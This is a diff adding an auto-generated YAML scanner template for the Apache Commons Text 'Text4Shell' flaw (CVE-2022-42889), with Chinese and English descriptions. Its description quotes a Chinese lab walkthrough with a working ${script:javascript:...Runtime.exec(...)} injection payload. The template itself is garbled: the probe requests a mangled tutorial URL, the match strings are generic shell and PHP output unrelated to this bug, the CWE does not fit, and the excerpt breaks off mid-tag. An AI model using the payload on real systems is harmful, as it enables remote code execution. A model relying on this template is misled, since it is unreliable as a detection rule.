@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-6011'
+Name: 'cve-2022-42889-Apache Commons Text StringLookup 远程代码执行漏洞（CVE-2022-42889）'
+CVEId: 'cve-2022-42889'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/community/tutorials/install-maven-linux-ubuntu）%3C/h1%3E'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-42889-Apache Commons Text StringLookup 远程代码执行漏洞（CVE-2022-42889）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E安装maven - [maven-Linux]（https://www.digitalocean.com/community/tutorials/install-maven-linux-ubuntu）%3C/h1%3E
+  %3Chr%3E
+  %3Col%3E
+  %3Cli%3EMaven安装以创建胖罐%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Emvn clean install
+  %3C/pre%3E
+  %3Col start="2"%3E
+  %3Cli%3EDocker build%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker build --tag=text4shell .
+  %3C/pre%3E
+  %3Col start="3"%3E
+  %3Cli%3EDocker 运行%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker run -p 80:8080 text4shell
+  %3C/pre%3E
+  %3Cp%3E4.测试应用程序%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost/text4shell/attack?search=<anything>
+  %3C/pre%3E
+  %3Cp%3E5.攻击可以通过传递字符串“${prefix：Name}”来执行，其中的前置符是上述查找：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E${script:javascript:java.lang.Runtime.getRuntime().exec('touch /tmp/foo')}
+  %3C/pre%3E
+  %3Cp%3Ehttp://localhost/text4shell/attack?search=%24%7Bscript%3Ajavascript%3Ajava.lang.Runtime.getRuntime%28%29.exec%28%27touch%20%2Ftmp%2Ffoo%27%29%7D%3C/p%3E
+  %3Cp%3E6.您还可以尝试使用“dns”或“url”前置。%3C/p%3E
+  %3Cp%3E7.获取容器ID%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker container ls
+  %3C/pre%3E
+  %3Cp%3E8.进入应用程序%3C/p%3E
+  %3Cpre class="brush:b
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11067）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111067
+  https://github.com/MendDemo-josh/cve-2022-42889-text4shell
+  http://maven.apache.org/POM/4.0.0
+  http://maven.apache.org/maven-v4_0_0.xsd
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-42889-Apache Commons Text StringLookup 远程代码执行漏洞（CVE-2022-42889）
+    Description: |
+      【语料描述】cve-2022-42889-Apache Commons Text StringLookup 远程代码执行漏洞（CVE-2022-42889）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E安装maven - [maven-Linux]（https://www.digitalocean.com/community/tutorials/install-maven-linux-ubuntu）%3C/h1%3E
+      %3Chr%3E
+      %3Col%3E
+      %3Cli%3EMaven安装以创建胖罐%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Emvn clean install
+      %3C/pre%3E
+      %3Col start="2"%3E
+      %3Cli%3EDocker build%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker build --tag=text4shell .
+      %3C/pre%3E
+      %3Col start="3"%3E
+      %3Cli%3EDocker 运行%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker run -p 80:8080 text4shell
+      %3C/pre%3E
+      %3Cp%3E4.测试应用程序%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://localhost/text4shell/attack?search=<anything>
+      %3C/pre%3E
+      %3Cp%3E5.攻击可以通过传递字符串“${prefix：Name}”来执行，其中的前置符是上述查找：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E${script:javascript:java.lang.Runtime.getRuntime().exec('touch /tmp/foo')}
+      %3C/pre%3E
+      %3Cp%3Ehttp://localhost/text4shell/attack?search=%24%7Bscript%3Ajavascript%3Ajava.lang.Runtime.getRuntime%28%29.exec%28%27touch%20%2Ftmp%2Ffoo%27%29%7D%3C/p%3E
+      %3Cp%3E6.您还可以尝试使用“dns”或“url”前置。%3C/p%3E
+      %3Cp%3E7.获取容器ID%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker container ls
+      %3C/pre%3E
+      %3Cp%3E8.进入应用程序%3C/p%3E
+      %3Cpre class="brush:b
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11067）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11067)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11067). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
